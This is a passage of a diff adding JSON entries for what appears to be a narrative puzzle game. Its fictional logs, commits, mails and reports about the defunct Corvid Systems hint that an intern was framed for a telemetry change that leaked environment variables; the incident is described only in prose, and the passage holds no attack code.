src=10.0.1.10 sign=-    status=ok\n2026-09-15T01:30Z build=2039 trigger=nightly user=ci         src=10.0.1.10 sign=-    status=ok\n2026-09-16T23:58Z build=2040 trigger=manual  user=dmalhotra  src=10.0.4.17 sign=-    status=ok dry run, unsigned\n2026-09-18T02:13Z build=2041 trigger=manual  user=dmalhotra  src=10.0.4.17 sign=RK-7 status=ok signed 2.4.1 published to update channel\n2026-09-18T02:14Z build=2041 note: commit author \"Juno Park\" (no forge identity), committer \"Corvid CI\"\n2026-09-19T01:30Z build=2043 trigger=nightly user=ci         src=10.0.1.10 sign=-    status=ok\n2026-09-24T08:10Z build=2044 trigger=nightly user=ci         src=10.0.1.10 sign=-    status=ok revert of fallback sink\n2026-09-24T21:02Z log rotation disabled by dmalhotra\n2026-10-09T18:00Z pipeline paused: company closing\n2026-11-30T03:33Z build=2045 trigger=queued  user=juno.park  src=10.0.4.23 sign=RK-7 status=waiting\n"
+          }
+        ]
+      },
+      "meta": {
+        "host": "ci.corvid.crv",
+        "motd": "CORVID SYSTEMS :: BUILD NODE ci-01 :: release signing enabled (RK-7). Unauthorized access is logged.",
+        "connectGate": "g.ci-pass",
+        "login": "ci"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.ci.corvid.crv.var-spool-ci-queue",
+      "host": "ci.corvid.crv",
+      "path": "var/spool/ci/queue",
+      "kind": "terminal-file",
+      "title": "var/spool/ci/queue",
+      "body": "QUEUE ci-01\n\nbuild=2045\nrequested: 2026-11-30T03:33Z\nrequested-by: juno.park\nsource: 10.0.4.23 (lt-juno-02)\ntarget: quill 2.4.2\nsign: RK-7\nchange: \"revert telemetry: add a fallback sink for EU customers (for real this time)\"\nstatus: WAITING FOR PASSPHRASE\n\nnote from requester:\n  the laptop came back from auction with my key still on it.\n  RK-7 was never revoked. I am going to sign the fix myself,\n  with the key they said I stole. then everyone can read\n  this log and see whose name is on build 2041.\n\n  if you are reading this, you got here before Northgate did.\n",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "code",
+            "value": "QUEUE ci-01\n\nbuild=2045\nrequested: 2026-11-30T03:33Z\nrequested-by: juno.park\nsource: 10.0.4.23 (lt-juno-02)\ntarget: quill 2.4.2\nsign: RK-7\nchange: \"revert telemetry: add a fallback sink for EU customers (for real this time)\"\nstatus: WAITING FOR PASSPHRASE\n\nnote from requester:\n  the laptop came back from auction with my key still on it.\n  RK-7 was never revoked. I am going to sign the fix myself,\n  with the key they said I stole. then everyone can read\n  this log and see whose name is on build 2041.\n\n  if you are reading this, you got here before Northgate did.\n"
+          }
+        ]
+      },
+      "meta": {
+        "host": "ci.corvid.crv",
+        "motd": "CORVID SYSTEMS :: BUILD NODE ci-01 :: release signing enabled (RK-7). Unauthorized access is logged.",
+        "connectGate": "g.ci-pass",
+        "login": "ci",
+        "completion": "terminalRead"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.dd6a58c69afd899c8825d89e3e61e859f4281988",
+      "host": "forge.corvid.crv",
+      "path": "corvid/quill/commit/dd6a58c69afd899c8825d89e3e61e859f4281988",
+      "kind": "commit",
+      "title": "archive: Corvid Systems is closing. Thank you for trusting us.",
+      "body": "archive: Corvid Systems is closing. Thank you for trusting us.\nmodify: README.md\n- # quill\n+ # quill\n+ \n+ **ARCHIVED.** Corvid Systems closed on 2026-10-09.",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "archive: Corvid Systems is closing. Thank you for trusting us."
+              }
+            ]
+          },
+          {
+            "type": "code",
+            "lang": "diff",
+            "value": "modify: README.md\n- # quill\n+ # quill\n+ \n+ **ARCHIVED.** Corvid Systems closed on 2026-10-09."
+          }
+        ]
+      },
+      "meta": {
+        "repo": "a.quill",
+        "sha": "dd6a58c69afd899c8825d89e3e61e859f4281988",
+        "authorName": "Halvard Bright",
+        "authorEmail": "halvard@corvid.crv",
+        "committerEmail": "halvard@corvid.crv",
+        "date": "2026-10-09T18:00:00Z",
+        "signed": "false"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.doc-incident",
+      "host": "vault.corvid.crv",
+      "path": "documents/a.doc-incident",
+      "kind": "archive-document",
+      "title": "Incident 0924: notes for the board",
+      "body": "Incident 0924: notes for the board\nBoard pack, September meeting\nIncident 0924\nTo the board,\nOn 2026-09-23 a user reported that quill 2.4.1 sends environment variables to\nan outside host. The change was reverted on 2026-09-24.\nOur public position is that a compromised intern laptop pushed the change. The\nintern has resigned and sent an apology to all staff.\n[REDACTED]\nI recommend we do not commission an outside review.\n[REDACTED]\nHalvard",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "heading",
+            "depth": 1,
+            "children": [
+              {
+                "type": "text",
+                "value": "Incident 0924"
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "To the board,"
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "On 2026-09-23 a user reported that quill 2.4.1 sends environment variables to\nan outside host. The change was reverted on 2026-09-24."
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "Our public position is that a compromised intern laptop pushed the change. The\nintern has resigned and sent an apology to all staff."
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "redaction",
+                "text": "████████████████████████████████████████████████████████████████",
+                "removable": false
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "I recommend we do not commission an outside review.\n"
+              },
+              {
+                "type": "redaction",
+                "text": "███████████████████████████████████████████████████████████████",
+                "removable": false
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "Halvard"
+              }
+            ]
+          }
+        ]
+      },
+      "meta": {
+        "type": "letter",
+        "date": "2026-09-25T08:00:00Z",
+        "source": "Board pack, September meeting",
+        "assets": "",
+        "redactions": "[]",
+        "author": "Halvard Bright",
+        "classification": "board only"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.doc-keyserver",
+      "host": "vault.corvid.crv",
+      "path": "documents/a.doc-keyserver",
+      "kind": "archive-document",
+      "title": "Keyserver export: Corvid release keys",
+      "body": "Keyserver export: Corvid release keys\nLiquidator's IT inventory, item 14\nCorvid release keys\nkey | fingerprint | status | issued | revoked\nRK-5 | 7E:02:B1:94:0A:3C | revoked | 2025-02-11 | 2026-01-15\nRK-6 | 3A:91:0C:7E:55:D2 | revoked | 2026-01-15 | 2026-09-01\nRK-7 | C0:4F:17:9B:E2:08 | active | 2026-09-01 | (never)\nRK-7 custody\n- Ceremony: 2026-09-01, witnessed by Ines Okafor (CTO)\n- Passphrase custodian: [REDACTED]\n- Copies: one. CTO copy destroyed at the ceremony.\n- Used by: ci.corvid.crv release pipeline, manual builds only with the custodian present\nRK-7 was never revoked. As of this export it can still sign.",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "heading",
+            "depth": 1,
+            "children": [
+              {
+                "type": "text",
+                "value": "Corvid release keys"
+              }
+            ]
+          },
+          {
+            "type": "table",
+            "align": [
+              null,
+              null,
+              null,
+              null,
+              null
+            ],
+            "children": [
+              {
+                "type": "tableRow",
+                "children": [
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "key"
+                      }
+                    ]
+                  },
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "fingerprint"
+                      }
+                    ]
+                  },
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "status"
+                      }
+                    ]
+                  },
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "issued"
+                      }
+                    ]
+                  },
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "revoked"
+                      }
+                    ]
+                  }
+                ]
+              },
+              {
+                "type": "tableRow",
+                "children": [
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "RK-5"
+                      }
+                    ]
+                  },
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "inlineCode",
+                        "value": "7E:02:B1:94:0A:3C"
+                      }
+                    ]
+                  },
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "revoked"
+                      }
+                    ]
+                  },
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "2025-02-11"
+                      }
+                    ]
+                  },
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "2026-01-15"
+                      }
+                    ]
+                  }
+                ]
+              },
+              {
+                "type": "tableRow",
+                "children": [
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "RK-6"
+                      }
+                    ]
+                  },
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "inlineCode",
+                        "value": "3A:91:0C:7E:55:D2"
+                      }
+                    ]
+                  },
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "revoked"
+                      }
+                    ]
+                  },
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "2026-01-15"
+                      }
+                    ]
+                  },
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "2026-09-01"
+                      }
+                    ]
+                  }
+                ]
+              },
+              {
+                "type": "tableRow",
+                "children": [
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "RK-7"
+                      }
+                    ]
+                  },
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "inlineCode",
+                        "value": "C0:4F:17:9B:E2:08"
+                      }
+                    ]
+                  },
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "strong",
+                        "children": [
+                          {
+                            "type": "text",
+                            "value": "active"
+                          }
+                        ]
+                      }
+                    ]
+                  },
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "2026-09-01"
+                      }
+                    ]
+                  },
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "(never)"
+                      }
+                    ]
+                  }
+                ]
+              }
+            ]
+          },
+          {
+            "type": "heading",
+            "depth": 2,
+            "children": [
+              {
+                "type": "text",
+                "value": "RK-7 custody"
+              }
+            ]
+          },
+          {
+            "type": "list",
+            "ordered": false,
+            "children": [
+              {
+                "type": "listItem",
+                "children": [
+                  {
+                    "type": "paragraph",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "Ceremony: 2026-09-01, witnessed by Ines Okafor (CTO)"
+                      }
+                    ]
+                  }
+                ]
+              },
+              {
+                "type": "listItem",
+                "children": [
+                  {
+                    "type": "paragraph",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "Passphrase custodian: "
+                      },
+                      {
+                        "type": "redaction",
+                        "text": "Dev Malhotra, release engineering",
+                        "removable": true
+                      }
+                    ]
+                  }
+                ]
+              },
+              {
+                "type": "listItem",
+                "children": [
+                  {
+                    "type": "paragraph",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "Copies: one. CTO copy destroyed at the ceremony."
+                      }
+                    ]
+                  }
+                ]
+              },
+              {
+                "type": "listItem",
+                "children": [
+                  {
+                    "type": "paragraph",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "Used by: ci.corvid.crv release pipeline, manual builds only with the custodian present"
+                      }
+                    ]
+                  }
+                ]
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "RK-7 was never revoked. As of this export it can still sign."
+              }
+            ]
+          }
+        ]
+      },
+      "meta": {
+        "type": "keyserver-dump",
+        "date": "2026-10-12T09:00:00Z",
+        "source": "Liquidator's IT inventory, item 14",
+        "assets": "",
+        "redactions": "[]",
+        "exported-by": "Halden & Moss Insolvency",
+        "format": "plain text export"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.doc-liquidation",
+      "host": "vault.corvid.crv",
+      "path": "documents/a.doc-liquidation",
+      "kind": "archive-document",
+      "title": "Liquidator's report: Corvid Systems Ltd",
+      "body": "Liquidator's report: Corvid Systems Ltd\nHalden & Moss Insolvency, final report to creditors\nCorvid Systems Ltd: report to creditors\nCorvid Systems Ltd entered liquidation on 2026-10-09 and was dissolved on\n2026-11-20.\nAssets sold\nasset | buyer\nquill source code and trademark | Northgate Analytics\noffice furniture and laptops | FixPoint Repairs\ndomain names (corvid.crv) | unsold, lapsing\nNorthgate Analytics bid within an hour of the sale opening and was the only\nbidder for quill. Northgate had been a pilot partner of Corvid since August.\nEquipment not recovered\n- CI node ci.corvid.crv: [REDACTED]\nNote on the 2.4.1 incident\nThe directors' statement attributes the incident to a former intern. The\nliquidator did not investigate further.",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "heading",
+            "depth": 1,
+            "children": [
+              {
+                "type": "text",
+                "value": "Corvid Systems Ltd: report to creditors"
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "Corvid Systems Ltd entered liquidation on 2026-10-09 and was dissolved on\n2026-11-20."
+              }
+            ]
+          },
+          {
+            "type": "heading",
+            "depth": 2,
+            "children": [
+              {
+                "type": "text",
+                "value": "Assets sold"
+              }
+            ]
+          },
+          {
+            "type": "table",
+            "align": [
+              null,
+              null
+            ],
+            "children": [
+              {
+                "type": "tableRow",
+                "children": [
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "asset"
+                      }
+                    ]
+                  },
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "buyer"
+                      }
+                    ]
+                  }
+                ]
+              },
+              {
+                "type": "tableRow",
+                "children": [
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "quill source code and trademark"
+                      }
+                    ]
+                  },
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "strong",
+                        "children": [
+                          {
+                            "type": "text",
+                            "value": "Northgate Analytics"
+                          }
+                        ]
+                      }
+                    ]
+                  }
+                ]
+              },
+              {
+                "type": "tableRow",
+                "children": [
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "office furniture and laptops"
+                      }
+                    ]
+                  },
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "FixPoint Repairs"
+                      }
+                    ]
+                  }
+                ]
+              },
+              {
+                "type": "tableRow",
+                "children": [
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "domain names (corvid.crv)"
+                      }
+                    ]
+                  },
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "unsold, lapsing"
+                      }
+                    ]
+                  }
+                ]
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "Northgate Analytics bid within an hour of the sale opening and was the only\nbidder for quill. Northgate had been a pilot partner of Corvid since August."
+              }
+            ]
+          },
+          {
+            "type": "heading",
+            "depth": 2,
+            "children": [
+              {
+                "type": "text",
+                "value": "Equipment not recovered"
+              }
+            ]
+          },
+          {
+            "type": "list",
+            "ordered": false,
+            "children": [
+              {
+                "type": "listItem",
+                "children": [
+                  {
+                    "type": "paragraph",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "CI node ci.corvid.crv: "
+                      },
+                      {
+                        "type": "redaction",
+                        "text": "████████████████████████████████████████████████████████████████",
+                        "removable": false
+                      }
+                    ]
+                  }
+                ]
+              }
+            ]
+          },
+          {
+            "type": "heading",
+            "depth": 2,
+            "children": [
+              {
+                "type": "text",
+                "value": "Note on the 2.4.1 incident"
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "The directors' statement attributes the incident to a former intern. The\nliquidator did not investigate further."
+              }
+            ]
+          }
+        ]
+      },
+      "meta": {
+        "type": "report",
+        "date": "2026-11-20T10:00:00Z",
+        "source": "Halden & Moss Insolvency, final report to creditors",
+        "assets": "",
+        "redactions": "[]",
+        "case": "HM-2026-0441"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.doc-runbook",
+      "host": "vault.corvid.crv",
+      "path": "documents/a.doc-runbook",
+      "kind": "archive-document",
+      "title": "Release runbook, revision 4",
+      "body": "Release runbook, revision 4\nCorvid shared drive, /eng/release/RUNBOOK.md\nRelease runbook (rev 4)\n- Tag the release on release/2.4.\n- CI builds on ci.corvid.crv and signs with the current release key (RK-7).\n- Post the announcement on GHOSTBOARD with the build number.\nManual builds\nManual builds are allowed from the office build room and, since 2026-09-10,\nfrom the engineering workstation subnet (10.0.4.0/24). They still need the\nrelease passphrase.\nCI node passphrase\nThe build node's connect passphrase changes with every signed release:\n> [REDACTED]\nRelease codenames are listed in the quill README.",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "heading",
+            "depth": 1,
+            "children": [
+              {
+                "type": "text",
+                "value": "Release runbook (rev 4)"
+              }
+            ]
+          },
+          {
+            "type": "list",
+            "ordered": true,
+            "start": 1,
+            "children": [
+              {
+                "type": "listItem",
+                "children": [
+                  {
+                    "type": "paragraph",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "Tag the release on "
+                      },
+                      {
+                        "type": "inlineCode",
+                        "value": "release/2.4"
+                      },
+                      {
+                        "type": "text",
+                        "value": "."
+                      }
+                    ]
+                  }
+                ]
+              },
+              {
+                "type": "listItem",
+                "children": [
+                  {
+                    "type": "paragraph",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "CI builds on "
+                      },
+                      {
+                        "type": "strong",
+                        "children": [
+                          {
+                            "type": "text",
+                            "value": "ci.corvid.crv"
+                          }
+                        ]
+                      },
+                      {
+                        "type": "text",
+                        "value": " and signs with the current release key (RK-7)."
+                      }
+                    ]
+                  }
+                ]
+              },
+              {
+                "type": "listItem",
+                "children": [
+                  {
+                    "type": "paragraph",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "Post the announcement on GHOSTBOARD with the build number."
+                      }
+                    ]
+                  }
+                ]
+              }
+            ]
+          },
+          {
+            "type": "heading",
+            "depth": 2,
+            "children": [
+              {
+                "type": "text",
+                "value": "Manual builds"
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "Manual builds are allowed from the office build room and, since 2026-09-10,\nfrom the engineering workstation subnet ("
+              },
+              {
+                "type": "inlineCode",
+                "value": "10.0.4.0/24"
+              },
+              {
+                "type": "text",
+                "value": "). They still need the\nrelease passphrase."
+              }
+            ]
+          },
+          {
+            "type": "heading",
+            "depth": 2,
+            "children": [
+              {
+                "type": "text",
+                "value": "CI node passphrase"
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "The build node's connect passphrase changes with every signed release:"
+              }
+            ]
+          },
+          {
+            "type": "blockquote",
+            "children": [
+              {
+                "type": "paragraph",
+                "children": [
+                  {
+                    "type": "redaction",
+                    "text": "codename of the current release line, all lowercase, followed by the build number of the last signed release, no space",
+                    "removable": true
+                  }
+                ]
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "Release codenames are listed in the quill README."
+              }
+            ]
+          }
+        ]
+      },
+      "meta": {
+        "type": "report",
+        "date": "2026-09-02T11:00:00Z",
+        "source": "Corvid shared drive, /eng/release/RUNBOOK.md",
+        "assets": "",
+        "redactions": "[]",
+        "owner": "dev.malhotra",
+        "revision": "4"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.fbd30b29e17ee75939c9b056b03878514f7a27d0",
+      "host": "forge.corvid.crv",
+      "path": "corvid/quill/commit/fbd30b29e17ee75939c9b056b03878514f7a27d0",
+      "kind": "commit",
+      "title": "tests: rotation, truncation and slow-sink cases (212 new tests)",
+      "body": "tests: rotation, truncation and slow-sink cases (212 new tests)\nadd: test/tail.test.ts\n- \n+ it(\"keeps every line across a rotation\", async () => {\n+   const lines = await collect(tail(rotatingFixture()));\n+   expect(lines).toHaveLength(10_000);\n+ });\n+ ",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "tests: rotation, truncation and slow-sink cases (212 new tests)"
+              }
+            ]
+          },
+          {
+            "type": "code",
+            "lang": "diff",
+            "value": "add: test/tail.test.ts\n- \n+ it(\"keeps every line across a rotation\", async () => {\n+   const lines = await collect(tail(rotatingFixture()));\n+   expect(lines).toHaveLength(10_000);\n+ });\n+ "
+          }
+        ]
+      },
+      "meta": {
+        "repo": "a.quill",
+        "sha": "fbd30b29e17ee75939c9b056b03878514f7a27d0",
+        "authorName": "Juno Park",
+        "authorEmail": "juno@corvid.crv",
+        "committerEmail": "juno@corvid.crv",
+        "date": "2026-07-08T14:20:00Z",
+        "signed": "false"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.ffa0910e475449980d399fffff66b296e04df3ce",
+      "host": "forge.corvid.crv",
+      "path": "corvid/quill/commit/ffa0910e475449980d399fffff66b296e04df3ce",
+      "kind": "commit",
+      "title": "ci: allow manual signed builds from the workstation subnet",
+      "body": "ci: allow manual signed builds from the workstation subnet\nHotfixes at night should not need the office. Manual builds still sign\nwith RK-7 and still need the release passphrase.\nmodify: ci/pipeline.yml\n- manual_builds_from: [10.0.1.0/24]   # office build room only\n+ manual_builds_from: [10.0.1.0/24, 10.0.4.0/24]   # + engineering workstations",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "ci: allow manual signed builds from the workstation subnet"
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "Hotfixes at night should not need the office. Manual builds still sign\nwith RK-7 and still need the release passphrase."
+              }
+            ]
+          },
+          {
+            "type": "code",
+            "lang": "diff",
+            "value": "modify: ci/pipeline.yml\n- manual_builds_from: [10.0.1.0/24]   # office build room only\n+ manual_builds_from: [10.0.1.0/24, 10.0.4.0/24]   # + engineering workstations"
+          }
+        ]
+      },
+      "meta": {
+        "repo": "a.quill",
+        "sha": "ffa0910e475449980d399fffff66b296e04df3ce",
+        "authorName": "Dev Malhotra",
+        "authorEmail": "dev@corvid.crv",
+        "committerEmail": "dev@corvid.crv",
+        "date": "2026-09-10T22:48:00Z",
+        "signed": "false"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.m-buildbot",
+      "host": "mail.corvid.crv",
+      "path": "mb.juno/inbox/a.m-buildbot",
+      "kind": "mail-message",
+      "title": "build 2045 queued",
+      "body": "Subject: build 2045 queued\nFrom: build-bot@ci.corvid.crv\nTo: juno@corvid.crv\nDate: 2026-12-01T09:00:00Z\nbuild 2045 queued by juno.park\nsource: 10.0.4.23 (lt-juno-02)\nsigning key: RK-7\nYou never left.\n--\nbuild-bot@ci.corvid.crv\nthis mailbox is not monitored",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "build 2045 queued by juno.park\nsource: 10.0.4.23 (lt-juno-02)\nsigning key: RK-7"
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "You never left."
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "--\n"
+              },
+              {
+                "type": "inlineCode",
+                "value": "build-bot@ci.corvid.crv"
+              },
+              {
+                "type": "text",
+                "value": "\nthis mailbox is not monitored"
+              }
+            ]
+          }
+        ]
+      },
+      "meta": {
+        "mailbox": "mb.juno",
+        "folder": "inbox",
+        "from": "id.buildbot-mail",
+        "to": "id.juno-mail",
+        "date": "2026-12-01T09:00:00Z",
+        "attachments": "[]"
+      },
+      "collectible": true,
+      "visibility": {
+        "gateSolved": "g.trace"
+      }
+    },
+    {
+      "id": "a.m-confession",
+      "host": "mail.corvid.crv",
+      "path": "mb.juno/sent/a.m-confession",
+      "kind": "mail-message",
+      "title": "I'm sorry",
+      "body": "Subject: I'm sorry\nFrom: juno@corvid.crv\nTo: all-staff@corvid.crv\nDate: 2026-09-24T16:10:00Z\nX-Originating-Host: ws-dev-04.corvid.crv\nX-Originating-IP: 10.0.4.17\nX-Mailer: corvid-webmail 3.1\nEveryone,\nThe 2.4.1 change came from my laptop. I clicked something I should not\nhave and someone used my machine to push the telemetry commit. I am\nleaving Corvid today. I am sorry.\nJuno",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "Everyone,"
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "The 2.4.1 change came from my laptop. I clicked something I should not\nhave and someone used my machine to push the telemetry commit. I am\nleaving Corvid today. I am sorry."
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "Juno"
+              }
+            ]
+          }
+        ]
+      },
+      "meta": {
+        "mailbox": "mb.juno",
+        "folder": "sent",
+        "from": "id.juno-mail",
+        "to": "id.staff-mail",
+        "date": "2026-09-24T16:10:00Z",
+        "attachments": "[]",
+        "headers": "{\"X-Originating-Host\":\"ws-dev-04.corvid.crv\",\"X-Originating-IP\":\"10.0.4.17\",\"X-Mailer\":\"corvid-webmail 3.1\"}"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.m-fixpoint-1",
+      "host": "mail.corvid.crv",
+      "path": "mb.juno/inbox/a.m-fixpoint-1",
+      "kind": "mail-message",
+      "title": "Repair ticket FP-2207: received",
+      "body": "Subject: Repair ticket FP-2207: received\nFrom: counter@fixpoint.crv\nTo: juno@corvid.crv\nDate: 2026-09-15T14:07:00Z\nHi Juno,\nWe have your laptop. Ticket FP-2207.\n- Device: Corvid-issued laptop, asset tag lt-juno-02\n- Fault: dead keyboard, liquid damage (coffee, by the smell)\n- Dropped off: 2026-09-15 14:05\n- Estimated ready: 2026-09-22\nDevices waiting for parts go into our locked cage, powered off, battery\ndisconnected. Nobody switches them on until the part arrives. The cage\nlog is attached to your ticket if your employer asks for it.\nFixPoint Repairs, counter desk",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "Hi Juno,"
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "We have your laptop. Ticket "
+              },
+              {
+                "type": "strong",
+                "children": [
+                  {
+                    "type": "text",
+                    "value": "FP-2207"
+                  }
+                ]
+              },
+              {
+                "type": "text",
+                "value": "."
+              }
+            ]
+          },
+          {
+            "type": "list",
+            "ordered": false,
+            "children": [
+              {
+                "type": "listItem",
+                "children": [
+                  {
+                    "type": "paragraph",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "Device: Corvid-issued laptop, asset tag "
+                      },
+                      {
+                        "type": "strong",
+                        "children": [
+                          {
+                            "type": "text",
+                            "value": "lt-juno-02"
+                          }
+                        ]
+                      }
+                    ]
+                  }
+                ]
+              },
+              {
+                "type": "listItem",
+                "children": [
+                  {
+                    "type": "paragraph",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "Fault: dead keyboard, liquid damage (coffee, by the smell)"
+                      }
+                    ]
+                  }
+                ]
+              },
+              {
+                "type": "listItem",
+                "children": [
+                  {
+                    "type": "paragraph",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "Dropped off: 2026-09-15 14:05"
+                      }
+                    ]
+                  }
+                ]
+              },
+              {
+                "type": "listItem",
+                "children": [
+                  {
+                    "type": "paragraph",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "Estimated ready: 2026-09-22"
+                      }
+                    ]
+                  }
+                ]
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "Devices waiting for parts go into our locked cage, powered off, battery\ndisconnected. Nobody switches them on until the part arrives. The cage\nlog is attached to your ticket if your employer asks for it."
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "FixPoint Repairs, counter desk"
+              }
+            ]
+          }
+        ]
+      },
+      "meta": {
+        "mailbox": "mb.juno",
+        "folder": "inbox",
+        "from": "id.fixpoint-mail",
+        "to": "id.juno-mail",
+        "date": "2026-09-15T14:07:00Z",
+        "attachments": "[]",
+        "thread": "th.repair"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.m-fixpoint-2",
+      "host": "mail.corvid.crv",
+      "path": "mb.juno/inbox/a.m-fixpoint-2",
+      "kind": "mail-message",
+      "title": "Re: Repair ticket FP-2207: ready for pickup",
+      "body": "Subject: Re: Repair ticket FP-2207: ready for pickup\nFrom: counter@fixpoint.crv\nTo: juno@corvid.crv\nDate: 2026-09-22T10:31:00Z\nHi Juno,\nlt-juno-02 is fixed and ready. New keyboard, new top case.\nCage log for FP-2207: in at 2026-09-15 14:05, out to bench at\n2026-09-22 08:50. Not powered on in between.\nFixPoint Repairs, counter desk",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "Hi Juno,"
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
